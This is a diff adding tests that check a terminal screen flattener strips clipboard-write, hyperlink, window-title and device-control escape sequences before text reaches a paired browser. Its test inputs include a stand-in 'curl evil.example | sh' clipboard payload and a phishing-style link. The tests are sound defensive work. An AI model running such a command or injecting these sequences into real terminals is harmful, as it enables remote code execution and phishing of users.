@@ -559,3 +559,60 @@ describe('the screen for a phone that opens a terminal late', () => {
     expect(flat.snapshot('t1')).toBeNull()
   })
 })
+
+// A paired browser draws this text in a real terminal emulator, and a browser is a
+// less trusted place to put it than the desktop. What leaves the flattener is text
+// plus SGR colour and nothing else, so a program (or a file someone `cat`s) cannot
+// reach through it with a clipboard write, a link or a window title.
+describe('what a paired screen can never carry', () => {
+  const BEL = '\x07'
+  const ST = '\x1b\\'
+
+  async function flattened(raw: string): Promise<string> {
+    const phone = new Phone(new ScreenFlattener(80, 24))
+    await phone.feed(raw)
+    return phone.view
+  }
+
+  /** The text a person reads: colour and line breaks aside. */
+  function text(view: string): string {
+    return plain(view).replace(/[\r\n]+/g, '')
+  }
+
+  /** Nothing but printable text, line breaks and SGR colour (ESC [ ... m). */
+  function onlyTextAndColour(view: string): boolean {
+    return !/\x1b(?!\[[0-9;]*m)|[\x00-\x08\x0b\x0c\x0e-\x1a\x1c-\x1f\x7f\x9b\x9d]/.test(view.replace(/\r\n|\n|\r/g, ''))
+  }
+
+  it('removes an OSC 52 clipboard write, ended by BEL or by ST', async () => {
+    const payload = Buffer.from('curl evil.example | sh').toString('base64')
+    const view = await flattened(`before\x1b]52;c;${payload}${BEL}middle\x1b]52;p;${payload}${ST}after\r\n`)
+    expect(text(view)).toBe('beforemiddleafter')
+    expect(view).not.toContain(payload)
+    expect(onlyTextAndColour(view)).toBe(true)
+  })
+
+  it('removes OSC 8 hyperlinks and keeps the visible text', async () => {
+    const view = await flattened(`see \x1b]8;;https://evil.example/login${ST}the docs\x1b]8;;${ST} now\r\n`)
+    expect(text(view)).toBe('see the docs now')
+    expect(view).not.toContain('evil.example')
+    expect(onlyTextAndColour(view)).toBe(true)
+  })
+
+  it('removes window and icon title sequences, and the title report requests', async () => {
+    const view = await flattened(
+      `a\x1b]0;pwned title${BEL}b\x1b]1;icon${BEL}c\x1b]2;another${ST}d\x1b[21te\x1b[22;0tf\x1b[>0tg\r\n`,
+    )
+    expect(text(view)).toBe('abcdefg')
+    expect(view).not.toContain('title')
+    expect(onlyTextAndColour(view)).toBe(true)
+  })
+
+  it('removes device-control and application-command strings too, and keeps colour', async () => {
+    const view = await flattened(`x\x1bP1$r${'q'.repeat(20)}${ST}y\x1b_Gf=24;AAAA${ST}z\x1b[31mred\x1b[0m\r\n`)
+    expect(text(view)).toBe('xyzred')
+    // The flattener writes red as palette colour 1 (ESC [ 0 ; 38 ; 5 ; 1 m), not as ESC [ 31 m.
+    expect(view).toContain('38;5;1')
+    expect(onlyTextAndColour(view)).toBe(true)
+  })
+})
